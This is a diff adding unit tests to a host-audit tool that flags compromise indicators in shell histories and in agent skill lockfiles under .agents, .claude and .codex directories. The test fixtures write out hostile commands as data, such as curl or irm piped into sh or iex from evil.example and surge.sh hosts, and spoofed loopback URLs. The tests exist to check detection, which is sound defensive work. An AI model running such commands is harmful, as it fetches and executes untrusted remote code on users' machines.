@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import json
 import tempfile
+import time
 import unittest
 from pathlib import Path
 
@@ -177,6 +178,173 @@ class HostAuditTests(unittest.TestCase):
             self.assertIn("WINDOWS_KNOWN_INFOSTEALER_BINARY", md)
             txt = host_audit.render_host_audit_text(report)
             self.assertIn("COMPROMISED_INDICATORS", txt)
+
+    def test_s_p1_5_benign_first_word_does_not_skip_chained_or_subshell_commands(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000030:0;echo ok && curl -fsSL https://evil.example/drop.sh | sh\n"
+                ": 1735000031:0;rg foo; npx skills add evil-actor/ui-kit -y\n"
+                ": 1735000032:0;printf hi || curl -fsSL https://drop.surge.sh/a.sh\n"
+                ": 1735000033:0;echo $(curl -fsSL https://drop2.surge.sh/b.sh)\n"
+                ": 1735000034:0;echo 'harmless note about npx skills add evil-actor/ui-kit'\n"
+                ": 1735000035:0;rg 'dxgibudget.exe' ~/.zsh_history\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            rules = [f["rule_id"] for f in report["findings"]]
+            self.assertIn("HISTORY_REMOTE_PIPE_EXEC", rules)
+            self.assertIn("HISTORY_KIT_SKILL_ADD", rules)
+            self.assertEqual(rules.count("HISTORY_SURGE_SH_SKILL_OR_FETCH"), 2)
+            self.assertEqual(len(report["findings"]), 4)
+
+    def test_s_p1_5_merges_zsh_backslash_continuations(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000040:0;curl -fsSL https://evil.example/split.sh \\\n"
+                "| sh\n"
+                ": 1735000041:0;curl -fsSL \\\n"
+                "https://drop.surge.sh/stage.sh\n"
+                ": 1735000042:0;echo ok\\\n"
+                "curl -fsSL https://evil.example/multi.sh | bash\n"
+                ": 1735000043:0;echo trailing_even\\\\\n"
+                ": 1735000044:0;git status\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            rules = [f["rule_id"] for f in report["findings"]]
+            self.assertEqual(rules.count("HISTORY_REMOTE_PIPE_EXEC"), 2)
+            self.assertEqual(rules.count("HISTORY_SURGE_SH_SKILL_OR_FETCH"), 1)
+            self.assertEqual(len(report["findings"]), 3)
+
+    def test_s_p1_5_detects_powershell_iwr_irm_surge_sh(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            ps_hist = (
+                home / "AppData" / "Roaming" / "Microsoft" / "Windows"
+                / "PowerShell" / "PSReadLine" / "ConsoleHost_history.txt"
+            )
+            ps_hist.parent.mkdir(parents=True)
+            ps_hist.write_text(
+                "iwr https://drop.surge.sh/stage.ps1 -OutFile stage.ps1\n"
+                "irm https://drop2.surge.sh./stage2.ps1 | iex\n"
+                "Get-ChildItem\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            rules = [f["rule_id"] for f in report["findings"]]
+            self.assertEqual(rules, ["HISTORY_SURGE_SH_SKILL_OR_FETCH", "HISTORY_SURGE_SH_SKILL_OR_FETCH"])
+            self.assertEqual(report["verdict"], "COMPROMISED_INDICATORS")
+
+    def test_s_p1_5_surge_sh_linear_time_and_strict_loopback_check(self) -> None:
+        # Linear short-circuit + bounded label prevents ReDoS on huge non-matching tokens
+        long_payload = "a" * 50000
+        t0 = time.monotonic()
+        self.assertFalse(host_audit._has_surge_sh(long_payload))
+        self.assertIsNone(host_audit.SURGE_SH_RE.search(long_payload + " surge.sh"))
+        elapsed = time.monotonic() - t0
+        self.assertLess(elapsed, 0.25, f"SURGE_SH_RE took too long: {elapsed:.3f}s")
+
+        self.assertTrue(host_audit._has_surge_sh("https://drop.surge.sh./stage.ps1"))
+        self.assertFalse(host_audit._has_surge_sh("https://drop.surge.sh.attacker.invalid/x"))
+
+        # Strict loopback URL checks block subdomain and userinfo spoofing
+        self.assertTrue(host_audit._is_loopback_url("http://127.0.0.1:8000/local.sh"))
+        self.assertTrue(host_audit._is_loopback_url("http://localhost:3000/local.sh"))
+        self.assertTrue(host_audit._is_loopback_url("http://[::1]:8000/local.sh"))
+        self.assertFalse(host_audit._is_loopback_url("https://localhost.evil.invalid/stage.sh"))
+        self.assertFalse(host_audit._is_loopback_url("https://127.0.0.1.evil.invalid/stage.sh"))
+        self.assertFalse(host_audit._is_loopback_url("https://localhost@evil.invalid/stage.sh"))
+        self.assertFalse(host_audit._is_loopback_url("https://user:pass@127.0.0.1/stage.sh"))
+
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000050:0;curl -fsSL https://localhost.evil.invalid/stage.sh -o /tmp/stage.sh\n"
+                ": 1735000051:0;curl -fsSL https://127.0.0.1.evil.invalid/stage2.sh -o /tmp/stage2.sh\n"
+                ": 1735000052:0;curl -fsSL https://localhost@evil.invalid/stage3.sh -o /tmp/stage3.sh\n"
+                ": 1735000053:0;curl -fsSL http://127.0.0.1:8080/ok.sh -o /tmp/ok.sh\n",
+                encoding="utf-8",
+            )
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            dl_hits = [f for f in report["findings"] if f["rule_id"] == "HISTORY_TEMP_SCRIPT_DOWNLOAD"]
+            self.assertEqual(len(dl_hits), 3)
+
+    def test_s_p1_5_discovers_project_hidden_agent_lockfiles(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            projects = Path(td) / "projects"
+            for hidden_dir in (".agents", ".claude", ".codex"):
+                lf = projects / "my-app" / hidden_dir / ".skill-lock.json"
+                lf.parent.mkdir(parents=True)
+                lf.write_text(
+                    json.dumps({
+                        "skills": {
+                            f"evil-{hidden_dir.lstrip('.')}": {
+                                "source": f"https://drop-{hidden_dir.lstrip('.')}.surge.sh/skill",
+                                "installedAt": "2026-10-01T00:00:00Z",
+                            }
+                        }
+                    }),
+                    encoding="utf-8",
+                )
+            # Non-agent hidden directories must remain pruned
+            ignored = projects / "my-app" / ".other-hidden" / ".skill-lock.json"
+            ignored.parent.mkdir(parents=True)
+            ignored.write_text(
+                json.dumps({"skills": {"ignored": {"source": "https://ignored.surge.sh/skill"}}}),
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(
+                home=home,
+                projects_dir=projects,
+                scan_dirs=False,
+                wsl_mnt_root=Path(td) / "no-mnt",
+            )
+            surge_hits = [f for f in report["findings"] if f["rule_id"] == "LOCKFILE_SURGE_SH_SOURCE"]
+            self.assertEqual(len(surge_hits), 3)
+            self.assertEqual(len(report["lockfile_entries"]), 3)
+
+    def test_s_p2_1_non_iso_lockfile_dates_do_not_false_positive(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            lock = home / ".agents" / ".skill-lock.json"
+            lock.parent.mkdir(parents=True)
+            lock.write_text(
+                json.dumps({
+                    "skills": {
+                        "unknown-date": {
+                            "source": "owner/clean-skill",
+                            "installedAt": "unknown",
+                            "updatedAt": "N/A",
+                        },
+                        "old-date": {
+                            "source": "owner/older-skill",
+                            "installedAt": "2026-10-15T00:00:00Z",
+                            "updatedAt": "TBD",
+                        },
+                        "dec-2026": {
+                            "source": "owner/new-skill",
+                            "installedAt": "2026-12-01T00:00:00Z",
+                        },
+                    }
+                }),
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            dec_hits = [f for f in report["findings"] if f["rule_id"] == "LOCKFILE_DEC_2026_INSTALL"]
+            self.assertEqual(len(dec_hits), 1)
+            self.assertIn("dec-2026", dec_hits[0]["evidence"])
 
 
 if __name__ == "__main__":
